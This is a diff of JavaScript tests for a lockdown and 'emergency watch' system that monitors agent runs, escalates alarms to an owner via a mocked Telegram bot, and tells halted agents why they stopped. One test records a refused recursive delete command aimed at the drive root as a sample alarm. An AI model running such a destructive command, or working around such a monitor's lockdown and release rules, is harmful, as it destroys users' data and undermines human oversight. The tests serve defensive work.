+  const o3 = { dir: kept.dir, secretsDir: mkdtempSync(path.join(temp, 'secrets-')), fetch: tg.fetch, tell: () => {}, lockHooks: kept.h };
+  await setToken(BOT_TOKEN, { ...o3, fetch: fakeTelegram().fetch });
+  await handleUpdate(chatMessage(startLinking(o3).command), { ...o3, fetch: fakeTelegram().fetch });
+  await escalate(null, o3);
+  await handleUpdate(tap(`k:${callCode(tg)}`), o3);
+  assert.equal(narrowWhenUnreachable(o3, Date.now() + NARROW_MINUTES * 60_000 + 1000), null);
+  assert.equal(isLocked(kept.dir), true);
+
+  // The remote access attacked: nothing to park, so it stays total until the owner.
+  const remote = lockDir();
+  const calls4 = watchCalls();
+  await engage({ reason: 'x', by: 'auto', from: 'detection', evidence: [{ at: minutesAgo(1), kind: 'login_failed', detail: 'GET /api/state (not allowed in)', who: 'remote' }] }, { dir: remote, h: watchLockHooks(calls4) });
+  saveReview(readLockdown(remote).since, { status: 'escalated', at: new Date().toISOString(), decision: { release: false, outcome: 'escalated', reasons: ['no_culprit'] } }, remote);
+  const o4 = { dir: remote, secretsDir: mkdtempSync(path.join(temp, 'secrets-')), fetch: fakeTelegram().fetch, tell: () => {}, lockHooks: watchLockHooks(calls4) };
+  await escalate(null, o4);
+  assert.equal(narrowWhenUnreachable(o4), null);
+  assert.deepEqual([isLocked(remote), calls4.stops, calls4.resumed], [true, ['total'], []]);
+
+  // Nor a lockdown a person engaged: the owner's is theirs; an agent's (the command line) waits for the owner.
+  const agent = lockDir();
+  await engage({ reason: 'agent', by: 'step', from: 'cli' }, { dir: agent, h: watchLockHooks(watchCalls()) });
+  const o5 = { dir: agent, secretsDir: mkdtempSync(path.join(temp, 'secrets-')), fetch: fakeTelegram().fetch, tell: () => {}, lockHooks: watchLockHooks(watchCalls()) };
+  await escalate(null, o5);
+  assert.equal(narrowWhenUnreachable(o5), null);
+  assert.equal(isLocked(agent), true);
+});
+
+test("The owner's decision on what an alarm stopped: resume the task or leave it canceled; what was stopped only as a precaution resumes", async () => {
+  // A containment: the owner resumes the task, told it was released by the owner.
+  const c1 = watchCalls();
+  const d1 = lockDir();
+  const h1 = watchLockHooks(c1);
+  await engage({ reason: 'x', by: 'auto', from: 'detection', evidence: [ownDelete()] }, { dir: d1, h: h1 });
+  release({ by: 'owner', from: 'app', parked: 'resume' }, { dir: d1, h: h1 });
+  assert.deepEqual([c1.resumed, c1.noted, c1.alarms['run-1'].outcome, c1.alarms['run-1'].culprit], [['run-1'], [], 'owner', true]);
+  assert.deepEqual([readIncidents(d1).at(-1).parked, readLockdown(d1).active, readLockdown(d1).scope], ['resumed', false, null]);
+  assert.equal(readLockdown(d1).history.at(-1).contained.runs[0], 'run-1');
+  // Or discards it: it stays canceled, noted for when it is resumed by hand.
+  const c2 = watchCalls();
+  const d2 = lockDir();
+  const h2 = watchLockHooks(c2);
+  await engage({ reason: 'x', by: 'auto', from: 'detection', evidence: [ownDelete()] }, { dir: d2, h: h2 });
+  release({ by: 'owner', from: 'app', parked: 'keep' }, { dir: d2, h: h2 });
+  assert.deepEqual([c2.resumed, c2.noted, c2.alarms['run-1'].outcome, readIncidents(d2).at(-1).parked], [[], ['run-1'], 'owner', 'kept']);
+  // A total stop the detection engaged: what it stopped only as a precaution resumes; the tasks behind it as the owner chose.
+  const c3 = watchCalls();
+  const { dir: d3, h: h3 } = await twoProjectAlarm(c3);
+  release({ by: 'owner', from: 'app' }, { dir: d3, h: h3 });
+  assert.deepEqual([c3.resumed, c3.noted.sort()], [['run-2'], ['run-1', 'run-3']]);
+  // The owner's own lockdown: the runs it stopped stay canceled until resumed by hand, told why when they are.
+  const c4 = watchCalls();
+  const d4 = lockDir();
+  const h4 = watchLockHooks(c4);
+  await engage({ reason: 'mine', by: 'owner', from: 'app' }, { dir: d4, h: h4 });
+  release({ by: 'owner', from: 'app', parked: 'resume' }, { dir: d4, h: h4 });
+  assert.deepEqual([c4.resumed, c4.noted, c4.alarms['run-1'].culprit, c4.alarms['run-2'].outcome], [[], ['run-1', 'run-2'], false, 'owner']);
+});
+
+test('The resume notice: why an emergency alarm stopped the run, its command as written and how the alarm ended, told once (defect 78)', async () => {
+  const dir = lockDir();
+  const command = 'T=.tmp/test && \\\n  rm -r "$T/old"';
+  const signal = recordSignal('wide_delete', 'rm -r x', { who: 'step', run: 'run-1', step: '2', cwd: watchHome, command, refused: true, target: path.parse(watchHome).root, written: '\\', dir });
+  const state = { since: '2026-11-29T16:32:29.000Z', reason: 'an agent deleting a whole drive', evidence: [{ ...signal, command: 'clipped in lockdown.json' }] };
+  const mine = alarmNote(state, 'run-1', 'false_alarm', { dir });
+  assert.deepEqual([mine.culprit, mine.kind, mine.refused, mine.outcome, mine.since], [true, 'wide_delete', true, 'false_alarm', state.since]);
+  assert.equal(mine.command, 'T=.tmp/test && \\\nrm -r "$T/old"', 'the whole command from its signal, line breaks kept');
+  const lines = alarmLines(mine).join('\n');
+  for (const part of ['## Why your work stopped: an emergency alarm', 'over your own command', 'a deletion of a whole drive', 'refused: it did not run', mine.command, "How it ended: Chiefmate's emergency watch judged it a false alarm and released it", 'What stays barred', "Don't run it again", '.tmp/']) {
+    assert.ok(lines.includes(part), `the notice lacks "${part}"`);
+  }
+  // Each way it can end, in its own words.
+  assert.match(alarmLines({ ...mine, outcome: 'harmless' }).join('\n'), /found it harmless and released it at once/);
+  assert.match(alarmLines(alarmNote(state, 'run-1', 'owner', { dir })).join('\n'), /the owner reviewed it and let the work go on/);
+  // A run stopped by another task's alarm: nothing of its own to change.
+  const other = alarmNote(state, 'run-2', 'narrowed', { dir });
+  assert.deepEqual([other.culprit, other.command], [false, null]);
+  assert.match(alarmLines(other).join('\n'), /another task's command \(an agent deleting a whole drive\); nothing in your work caused it\.\nHow it ended: the alarm was narrowed/);
+  assert.ok(!alarmLines(other).join('\n').includes('What stays barred'));
+  // Told once, after the step's own turn; a live session hears it as itself.
+  const run = { alarm: mine };
+  const turn = alarmTurn("The step's turn.", run, '2026-11-29T17:00:00.000Z');
+  assert.ok(turn.startsWith("The step's turn.\n\n## Why your work stopped: an emergency alarm"));
+  assert.equal(run.alarm.told, '2026-11-29T17:00:00.000Z');
+  assert.equal(alarmTurn('Next.', run), 'Next.');
+  assert.equal(alarmTurn('Plain.', {}), 'Plain.');
+  assert.match(alarmLines(mine, { session: true }).join('\n'), /stopped this session over your own command/);
+  // What the alarm resumes or notes on a run waits for the run's own end.
+  let going = true;
+  setTimeout(() => (going = false), 30);
+  assert.equal(await whenStopped('run-1', { every: 5, wait: 2000, going: () => going }), true);
+  assert.equal(await whenStopped('run-1', { every: 5, wait: 20, going: () => true }), false);
 });
 
 test("The emergency watch's checks: folders created, GitHub reads, sending out, the step's log and the protected places", () => {
